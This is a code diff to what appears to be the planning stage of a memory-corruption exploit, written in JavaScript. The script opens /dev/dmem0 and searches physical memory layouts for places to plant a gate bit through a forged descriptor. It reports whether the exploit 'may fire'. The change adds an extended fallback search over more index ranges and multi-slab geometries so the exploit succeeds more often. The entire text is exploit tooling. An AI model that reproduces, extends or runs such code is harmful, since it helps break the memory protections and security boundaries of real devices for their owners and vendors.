@@ -27,6 +27,10 @@
  *     gate run
  *   - walks the four sweep plans and the (q, bit-offset, ORD0) + gate-block
  *     search exactly as stage 01 does, including its live jFree() checks
+ *   - if the primary search finds nothing: extended fallback over the full
+ *     structural q range 0x01..0xFFF and multi-slab geometry k=2..5
+ *     (V at A + k*0x14000, gate block Jg = Z + 0xA0000*k - 0x41040 + 1),
+ *     with gate runs bisected per slab; same assertion set
  *   - closes /dev/dmem0 and returns
  *       { verdict: "PLAN-OK" }                       -> press may fire
  *       { verdict: "NO-PLAN", failed: [...], ... }   -> cold boot needed
@@ -150,6 +154,45 @@
       if (J >= GRUNS[gi].lo && J <= GRUNS[gi].hi) return true;
     return false;
   }
+
+  /* ---- multi-slab gate geometry (same as stage 01) ------------------- */
+  var MAX_SLABS = 5, BLK_MAX = 0x300000;
+  var GATE_RUNS_K = {};
+  function slabOffK(k) { return ((0xA0000 * k) - 0x41040 + 1) >>> 0; }
+  function gateRunsK(k) {
+    if (GATE_RUNS_K[k]) return GATE_RUNS_K[k];
+    var off = slabOffK(k), res = [], WLk = [], guardk = 0;
+    for (var riK = 0; riK < RUNS.length; riK++) {
+      var loJ = RUNS[riK].lo + off;
+      var hiJ = RUNS[riK].lo + RUNS[riK].n + off;
+      if (loJ < 0 || hiJ <= loJ) continue;
+      if (hiJ > BLK_MAX) hiJ = BLK_MAX;
+      if (loJ >= hiJ) continue;
+      WLk.push([loJ, hiJ]);
+    }
+    while (WLk.length > 0 && guardk < 300 && res.length < 128) {
+      guardk++;
+      var sk = WLk.pop();
+      if (sk[1] - sk[0] < 1) continue;
+      var sAk = paOf(sk[0]), eAk = paOf(sk[1]);
+      var qk = dq(sAk.lo, sAk.hi, eAk.lo, eAk.hi, 0x10000);
+      if (qk.rc !== 0 || qk.nblk === 0) continue;
+      if (qk.blk < sk[0] || (qk.blk + qk.nblk) > sk[1]) continue;
+      res.push({ lo: qk.blk, n: qk.nblk, hi: qk.blk + qk.nblk - 1 });
+      WLk.push([sk[0], qk.blk]);
+      WLk.push([qk.blk + qk.nblk, sk[1]]);
+    }
+    res.sort(function (a, b) { return a.lo - b.lo; });
+    GATE_RUNS_K[k] = res;
+    return res;
+  }
+  function gateFreeK(k, b) {
+    var grk = gateRunsK(k);
+    for (var gik = 0; gik < grk.length; gik++)
+      if (b >= grk[gik].lo && b <= grk[gik].hi) return true;
+    return false;
+  }
+  function idxAFor(k, qq) { return ((0x2800 * k - 0x1041 + qq) >>> 0); }
   var NP = 1, IDX_W = 0x17BB, BIT_W = 0x3F, IDX_FB = 0x17BA, BIGVA = 0x8000000;
   /* 655 GATE: the gate bit is planted by 826289E0 from a forged descriptor
      (0x10000000 | ((0x17BF+q)<<6) | ((Z+1)&63), bit 23 clear -> write at
@@ -167,7 +210,7 @@
                      [128, 0x10000, 0x5200000],
                      [ 64, 0x10000, 0x5200000],
                      [ 32, 0x10000, 0x5200000]];
-  var q = -1, Z = -1, ORD0 = -1, NEED = -1, NORD = -1, NDESC_PLAN = -1, NFORGE_PLAN = -1;
+  var q = -1, Z = -1, ORD0 = -1, SLABS = 1, NEED = -1, NORD = -1, NDESC_PLAN = -1, NFORGE_PLAN = -1;
   var KMAX_FORGE = -1, FB_LOG2 = -1, DESC_FB = 0, NSWEEP = 0, SPACING = 0, PHYS0 = 0;
   var DESC0 = 0, DESCSTEP = 0, PLANTRY = [];
   for (var cI = 0; cI < SWEEP_PLANS.length && Z < 0; cI++) {
@@ -228,6 +271,63 @@
         }
       }
     }
+    // ---- EXTENDED / PRO FALLBACK (same rules as stage 01) ------------
+    var _fbMode = null;
+    if (Z < 0) {
+      var _fbSearch = function (qLoF, qHiF, tier, kSlab) {
+        for (var qf = qLoF; qf <= qHiF && Z < 0; qf++) {
+          var qBaseF = qf * 64;
+          for (var rf = 0; rf < RUNS.length && Z < 0; rf++) {
+            var rloF = RUNS[rf].lo, rhiF = RUNS[rf].lo + RUNS[rf].n - 1;
+            var bLoF = Math.max(0, Math.max(rloF - qBaseF, R0 - qBaseF));
+            var bHiF = Math.min(52, rhiF - 11 - qBaseF);
+            for (var bf = bLoF; bf <= bHiF && Z < 0; bf++) {
+              var zf = qBaseF + bf;
+              if (!rFree(zf, 12)) continue;
+              var jgf = (((0x2800 * kSlab - 0x1041 + qf) * 64) + bf + 1) >>> 0;
+              if (jgf >= BLK_MAX) continue;
+              if (kSlab === 1) { if (!inGate(jgf)) continue; }
+              else { if (!gateFreeK(kSlab, jgf)) continue; }
+              if (!jFree(jgf)) continue;
+              var PWLf = Q_LO * 64, PWHf = Q_HI * 64 + 63;
+              var candRawF = [];
+              for (var crf = 0; crf < RUNS.length; crf++) {
+                candRawF.push(RUNS[crf].lo);
+                if (RUNS[crf].n > NEED)
+                  candRawF.push(RUNS[crf].lo + RUNS[crf].n - NEED);
+              }
+              candRawF.push(qf * 64 + 64);
+              var candF = [], candLateF = [];
+              for (var c1f = 0; c1f < candRawF.length; c1f++) {
+                var cvf = candRawF[c1f];
+                if (cvf < 0) continue;
+                var cvsF = (cvf < R0) ? R0 : cvf;
+                if ((cvsF + NEED) <= PWLf || cvsF > PWHf) candF.push(cvf);
+                else candLateF.push(cvf);
+              }
+              for (var c2f = 0; c2f < candLateF.length; c2f++) candF.push(candLateF[c2f]);
+              for (var cif = 0; cif < candF.length && Z < 0; cif++) {
+                var o0f = candF[cif];
+                if (o0f < 0) continue;
+                if (o0f < R0) o0f = R0;
+                if (!((o0f + NEED) <= zf || o0f > (zf + 11))) continue;
+                if (!rFree(o0f, NEED)) continue;
+                q = qf; Z = zf; ORD0 = o0f; _fbMode = tier; SLABS = kSlab;
+              }
+            }
+          }
+        }
+      };
+      _fbSearch(0x41, 0x7F, "q0x41-0x7f", 1);
+      if (Z < 0) _fbSearch(0x01, 0x40, "q0x01-0x40", 1);
+      if (Z < 0) _fbSearch(0x80, 0xFFF, "q0x80-0xfff", 1);
+      if (Z < 0) {
+        for (var kF = 2; kF <= MAX_SLABS && Z < 0; kF++) {
+          gateRunsK(kF);
+          _fbSearch(0x41, 0x7F, "k" + kF + "-q0x41-0x7f", kF);
+        }
+      }
+    }
     PLANTRY.push({ nsweep: NSWEEP, need: NEED, nord: NORD, fits: Z >= 0 });
   }
 
@@ -235,8 +335,9 @@
   var liveOK = Z >= 0;
   if (liveOK) for (var fz = 0; fz < 12 && liveOK; fz++) if (!jFree(Z + fz)) liveOK = false;
   if (liveOK) for (var fo = 0; fo < NEED && liveOK; fo++) if (!jFree(ORD0 + fo)) liveOK = false;
-  if (!liveOK) { q = -1; Z = -1; ORD0 = -1; }
-  var idxA = Z < 0 ? -1 : (0x17BF + q) >>> 0;
+  if (!liveOK) { q = -1; Z = -1; ORD0 = -1; SLABS = 1; }
+  var idxA = Z < 0 ? -1 : idxAFor(SLABS, q);
+  var STRIDE = SLABS * 0x14000;
 
   /* ---- 7. gate: 655 descriptor (same as stage 01, no free block) ---- */
   var GATE_DESC = 0;
@@ -251,7 +352,7 @@
       gateSearch.chosen = { mode: "655", desc: h32(GATE_DESC),
         idx_gate: h32(idxG), bit_gate: bitG,
         lands: "A+0x" + (0x8278 + idxG * 8).toString(16)
-               + " = V+0x" + (0x8278 + idxG * 8 - 0x14000).toString(16) };
+               + " = V+0x" + (0x8278 + idxG * 8 - STRIDE).toString(16) };
     }
   }
 
@@ -260,13 +361,21 @@
   var gFree = Z >= 0 ? 1 : 0;   /* 655 gate: no free gate block to count */
   var A = {
     f1_window: Z >= 0,
-    f2_island: Z >= 0 && idxA <= IDX_CEIL && idxA >= IDX_FLOOR,
-    f2_gate_lvl1_path: Z >= 0 && (idxA >>> 6) === 0x60,
-    f2_vtree_path: Z >= 0 && (q >>> 6) === 1,
+    f2_island: Z >= 0 && q >= 1 && q <= 0xFFF
+               && SLABS >= 1 && SLABS <= MAX_SLABS
+               && idxA >= 0x17C0 && idxA < 0x40000
+               && (0x70 + q * 8 + 8) <= 0x8070,
+    f2_gate_lvl1_path: Z >= 0
+               && (0x8278 + (0x1000 + (idxA >>> 6)) * 8) >= 0x10480
+               && (0x8278 + (0x1000 + (idxA >>> 6)) * 8) < 0x14000
+               && (idxA >>> 12) < 64
+               && (0x8278 + 0x1040 * 8) < 0x10480,
+    f2_vtree_path: Z >= 0 && q >= 1 && q <= 0xFFF
+               && (0x1000 + (q >>> 6)) <= 0x103F && (q >>> 6) < 64,
     f3_qword: Z >= 0 && ((Z + 11) >>> 6) === q,
     f4_above_run: Z >= 0 && Z >= R0,
     f5_prime_hi: Z >= 0 && ((Z + 9) & 63) > ((Z + 7) & 63),
-    f6_gate_lands: Z >= 0 && (0x8278 + idxA * 8 - 0x14000) === (0x70 + q * 8),
+    f6_gate_lands: Z >= 0 && (0x8278 + idxA * 8 - STRIDE) === (0x70 + q * 8),
     f7_any_gate: gFree > 0,
     f8_triple_math: (0x8278 + IDX_W * 8 - 0x14000) === 0x50,
     f9_triple_desc: ((DESC_W >>> 6) & 0xFFFF) === IDX_W && (DESC_W & 63) === BIT_W
@@ -299,11 +408,11 @@
 
   var ok = failed.length === 0;
   var plan = ok ? {
-    q: h32(q), Z: h32(Z), idxA: h32(idxA), ORD0: h32(ORD0), NSWEEP: NSWEEP,
+    q: h32(q), Z: h32(Z), idxA: h32(idxA), slabs: SLABS, ORD0: h32(ORD0), NSWEEP: NSWEEP,
     NEED: NEED, NORD: NORD, KMAX: h32(KMAX_FORGE),
     gate_mode: "655", gate_desc: h32(GATE_DESC),
     gate_lands: "A+0x" + (0x8278 + idxA * 8).toString(16)
-                + " = V+0x" + (0x8278 + idxA * 8 - 0x14000).toString(16)
+                + " = V+0x" + (0x8278 + idxA * 8 - STRIDE).toString(16)
   } : null;
   var why = ok
     ? "this boot's DMEM map can host the step-1 plan; safe to fire"
